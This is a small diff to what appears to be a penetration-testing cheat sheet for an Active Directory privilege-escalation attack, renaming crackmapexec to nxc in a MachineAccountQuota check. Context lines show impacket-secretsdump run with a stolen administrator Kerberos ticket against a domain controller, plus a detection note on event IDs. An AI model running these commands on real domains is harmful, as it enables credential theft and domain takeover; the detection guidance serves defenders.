@@ -297,7 +297,7 @@ export KRB5CCNAME=administrator.ccache
 impacket-secretsdump -k -no-pass domain.local/administrator@<dc_fqdn>
 
 # Check if patched (MachineAccountQuota > 0 required)
-crackmapexec ldap <dc_ip> -u user -p pass -M maq
+nxc ldap <dc_ip> -u user -p pass -M maq
 ```
 
 **Detection**: Event ID 4741 (computer account created) + 4742 (account modified) in quick succession.
